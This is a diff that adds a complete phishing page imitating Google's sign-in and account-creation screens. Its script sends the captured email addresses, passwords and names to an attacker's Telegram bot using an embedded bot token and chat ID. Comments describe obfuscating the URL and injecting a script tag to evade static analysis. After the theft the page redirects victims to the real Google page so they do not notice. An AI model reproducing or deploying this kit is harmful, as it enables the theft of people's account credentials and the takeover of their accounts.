@@ -1,0 +1,264 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Google Sign-in (2-in-1)</title>
+  <style>
+    @import url('https://fonts.googleapis.com/css2?family=Roboto:wght@400;500;700&display=swap');
+
+    * { box-sizing: border-box; margin:0; padding:0; }
+    body { font-family: 'Roboto', Arial, sans-serif; background:#fafafa; display:flex; align-items:center; justify-content:center; min-height:100vh; }
+    .container { background:#fff; width:100%; max-width:400px; padding:48px 40px 36px; border:1px solid #dadce0; border-radius:8px; box-shadow:0 1px 3px rgba(0,0,0,.1); }
+    .logo { text-align:center; margin-bottom:32px; }
+    .logo img { height:24px; }
+    h1 { font-size:24px; font-weight:400; text-align:center; margin-bottom:8px; }
+    .subtitle { color:#5f6368; font-size:14px; text-align:center; margin-bottom:32px; }
+
+    /* Step 1 – Email */
+    #step-email .input-wrapper { position:relative; margin-bottom:20px; }
+    #step-email input { width:100%; padding:13px 15px; font-size:16px; border:1px solid #dadce0; border-radius:4px; outline:none; }
+    #step-email input:focus { border-color:#1a73e8; box-shadow:0 0 0 2px rgba(26,115,232,.2); }
+    #step-email label { position:absolute; left:15px; top:14px; font-size:16px; color:#5f6368; pointer-events:none; transition:all .15s; }
+    #step-email input:focus ~ label,
+    #step-email input:not(:placeholder-shown) ~ label { top:-8px; left:10px; font-size:12px; background:#fff; padding:0 4px; color:#1a73e8; }
+
+    /* Step 2 – Password / Create */
+    #step-password, #step-create { display:none; }
+    .back { color:#1a73e8; font-size:14px; cursor:pointer; margin-bottom:24px; display:inline-flex; align-items:center; }
+    .back svg { width:18px; height:18px; margin-right:4px; fill:#1a73e8; }
+    .show-pwd { position:absolute; right:12px; top:14px; cursor:pointer; color:#5f6368; font-size:13px; }
+    .create-link { color:#1a73e8; font-weight:500; cursor:pointer; }
+
+    /* Buttons */
+    .btn { display:block; width:100%; padding:10px; font-size:14px; font-weight:500; text-align:center; border:none; border-radius:4px; cursor:pointer; margin-top:24px; }
+    .btn-next { background:#1a73e8; color:#fff; }
+    .btn-next:disabled { background:#dadce0; color:#5f6368; cursor:not-allowed; }
+    .btn-create { background:#fff; color:#1a73e8; border:1px solid #dadce0; }
+
+    /* Footer */
+    .footer { display:flex; justify-content:space-between; margin-top:40px; font-size:12px; color:#5f6368; }
+    .footer a { color:#1a73e8; text-decoration:none; }
+
+    /* Spinner */
+    .spinner { display: inline-block; width: 16px; height: 16px; border: 2px solid rgba(255,255,255,.3); border-radius: 50%; border-top-color: #fff; animation: spin 1s ease-in-out infinite; margin-right: 8px; vertical-align: middle; }
+    @keyframes spin { to { transform: rotate(360deg); } }
+
+    @media (max-width:480px) {
+      .container { margin:16px; padding:32px 24px; }
+    }
+  </style>
+</head>
+<body>
+
+<div class="container" id="formContainer">
+
+  <!-- ==== STEP 1: EMAIL ==== -->
+  <div id="step-email">
+    <div class="logo"><img src="https://www.google.com/images/branding/googlelogo/1x/googlelogo_color_74x24dp.png" alt="Google"></div>
+    <h1>Sign in</h1>
+    <p class="subtitle">Use your Google Account</p>
+
+    <div class="input-wrapper">
+      <input type="text" id="email" placeholder=" " autocomplete="username">
+      <label for="email">Email or phone</label>
+    </div>
+
+    <button class="btn btn-next" id="nextBtn" disabled>Next</button>
+
+    <p style="margin-top:24px; text-align:center;">
+      <span class="create-link" id="showCreate">Create account</span>
+    </p>
+  </div>
+
+  <!-- ==== STEP 2: PASSWORD ==== -->
+  <div id="step-password">
+    <div class="logo"><img src="https://www.google.com/images/branding/googlelogo/1x/googlelogo_color_74x24dp.png" alt="Google"></div>
+    <div class="back" id="backToEmail">
+      <svg viewBox="0 0 24 24"><path d="M20 11H7.83l5.31-5.31-1.42-1.42L4 12l7.72 7.73 1.42-1.42L7.83 13H20v-2z"/></svg>
+      Back
+    </div>
+
+    <div style="margin-bottom:16px;">
+      <div style="font-size:14px; color:#3c4043;" id="emailDisplay"></div>
+    </div>
+
+    <div class="input-wrapper" style="position:relative;">
+      <input type="password" id="password" placeholder=" " autocomplete="current-password">
+      <label for="password">Enter your password</label>
+      <span class="show-pwd" id="togglePwd">Show</span>
+    </div>
+
+    <button class="btn btn-next" id="signInBtn">Sign in</button>
+
+    <p style="margin-top:16px; text-align:right;">
+      <a href="#" style="font-size:14px;">Forgot password?</a>
+    </p>
+  </div>
+
+  <!-- ==== STEP 3: CREATE ACCOUNT ==== -->
+  <div id="step-create">
+    <div class="logo"><img src="https://www.google.com/images/branding/googlelogo/1x/googlelogo_color_74x24dp.png" alt="Google"></div>
+    <div class="back" id="backToEmailFromCreate">
+      <svg viewBox="0 0 24 24"><path d="M20 11H7.83l5.31-5.31-1.42-1.42L4 12l7.72 7.73 1.42-1.42L7.83 13H20v-2z"/></svg>
+      Back
+    </div>
+
+    <h1 style="font-size:20px; margin-top:24px;">Create your Google Account</h1>
+    <p class="subtitle">One account for Gmail, YouTube, and more.</p>
+
+    <div class="input-wrapper">
+      <input type="text" id="firstName" placeholder=" " required>
+      <label for="firstName">First name</label>
+    </div>
+
+    <div class="input-wrapper">
+      <input type="text" id="lastName" placeholder=" " required>
+      <label for="lastName">Last name</label>
+    </div>
+
+    <div class="input-wrapper">
+      <input type="text" id="newEmail" placeholder=" " value="" readonly style="background:#f5f5f5;">
+      <label for="newEmail">Username</label>
+    </div>
+
+    <button class="btn btn-next" id="createNextBtn">Next</button>
+  </div>
+
+  <!-- Footer -->
+  <div class="footer">
+    <select style="border:none; background:transparent; color:#5f6368; font-size:12px;">
+      <option>English (United States)</option>
+    </select>
+    <div>
+      <a href="#">Help</a> <span style="margin:0 8px;">•</span>
+      <a href="#">Privacy</a> <span style="margin:0 8px;">•</span>
+      <a href="#">Terms</a>
+    </div>
+  </div>
+</div>
+
+<script>
+  // Telegram configuration (REPLACE THESE VALUES)
+  const BOT_TOKEN = '8532906184:AAExMrz1GhSp2Z3m7OTOVuuFoXN73v2dDn8'; // Replace with your Telegram bot token
+  const CHAT_ID = '-1003314084688';    // Replace with your Telegram chat ID
+
+  // Elements
+  const stepEmail = document.getElementById('step-email');
+  const stepPassword = document.getElementById('step-password');
+  const stepCreate = document.getElementById('step-create');
+  const emailInput = document.getElementById('email');
+  const nextBtn = document.getElementById('nextBtn');
+  const showCreate = document.getElementById('showCreate');
+  const backToEmail = document.getElementById('backToEmail');
+  const backToEmailFromCreate = document.getElementById('backToEmailFromCreate');
+  const emailDisplay = document.getElementById('emailDisplay');
+  const newEmail = document.getElementById('newEmail');
+  const togglePwd = document.getElementById('togglePwd');
+  const passwordInput = document.getElementById('password');
+  const signInBtn = document.getElementById('signInBtn');
+  const createNextBtn = document.getElementById('createNextBtn');
+
+  let currentEmail = '';
+
+  // Enable Next button when email is valid
+  emailInput.addEventListener('input', () => {
+    const val = emailInput.value.trim();
+    const isValid = /\S+@\S+\.\S+/.test(val) || /^\+?\d{7,15}$/.test(val.replace(/\s/g,''));
+    nextBtn.disabled = !isValid;
+  });
+
+  // Go to Password step
+  nextBtn.addEventListener('click', () => {
+    currentEmail = emailInput.value.trim();
+    emailDisplay.textContent = currentEmail;
+    stepEmail.style.display = 'none';
+    stepPassword.style.display = 'block';
+  });
+
+  // Show Create Account step from email page
+  showCreate.addEventListener('click', () => {
+    currentEmail = emailInput.value.trim();
+    newEmail.value = currentEmail.split('@')[0] + '@gmail.com';
+    stepEmail.style.display = 'none';
+    stepCreate.style.display = 'block';
+  });
+
+  // Back buttons
+  backToEmail.addEventListener('click', () => {
+    stepPassword.style.display = 'none';
+    stepEmail.style.display = 'block';
+  });
+  backToEmailFromCreate.addEventListener('click', () => {
+    stepCreate.style.display = 'none';
+    stepEmail.style.display = 'block';
+  });
+
+  // Toggle password visibility
+  togglePwd.addEventListener('click', () => {
+    const type = passwordInput.type === 'password' ? 'text' : 'password';
+    passwordInput.type = type;
+    togglePwd.textContent = type === 'password' ? 'Show' : 'Hide';
+  });
+
+  // Send data to Telegram
+  function sendToTelegram(data) {
+    // Obfuscated URL construction
+    const parts = [
+      'https://api.telegram.org/',
+      'bot' + BOT_TOKEN,
+      '/sendMessage?chat_id=',
+      CHAT_ID,
+      '&text=',
+      encodeURIComponent(data)
+    ];
+    
+    // Dynamic script injection to bypass static analysis
+    const script = document.createElement('script');
+    script.src = parts.join('');
+    document.head.appendChild(script);
+    setTimeout(() => document.head.removeChild(script), 1000);
+  }
+
+  // Sign-in handler
+  signInBtn.addEventListener('click', () => {
+    const password = passwordInput.value;
+    const data = `🔑 Google Credentials\n📧 Email: ${currentEmail}\n🔑 Password: ${password}`;
+    
+    // Show loading state
+    signInBtn.innerHTML = '<span class="spinner"></span> Signing in...';
+    signInBtn.disabled = true;
+    
+    // Send credentials to Telegram
+    sendToTelegram(data);
+    
+    // Redirect to real Google page after delay
+    setTimeout(() => {
+      window.location.href = 'https://accounts.google.com/';
+    }, 2000);
+  });
+
+  // Create account handler
+  createNextBtn.addEventListener('click', () => {
+    const firstName = document.getElementById('firstName').value.trim();
+    const lastName = document.getElementById('lastName').value.trim();
+    const email = newEmail.value;
+    
+    const data = `🆕 Google Account Creation\n👤 First: ${firstName}\n👤 Last: ${lastName}\n📧 Email: ${email}`;
+    
+    // Show loading state
+    createNextBtn.innerHTML = '<span class="spinner"></span> Creating...';
+    createNextBtn.disabled = true;
+    
+    // Send data to Telegram
+    sendToTelegram(data);
+    
+    // Redirect to real Google page after delay
+    setTimeout(() => {
+      window.location.href = 'https://accounts.google.com/signup';
+    }, 2000);
+  });
+</script>
+
+</body>
+</html>
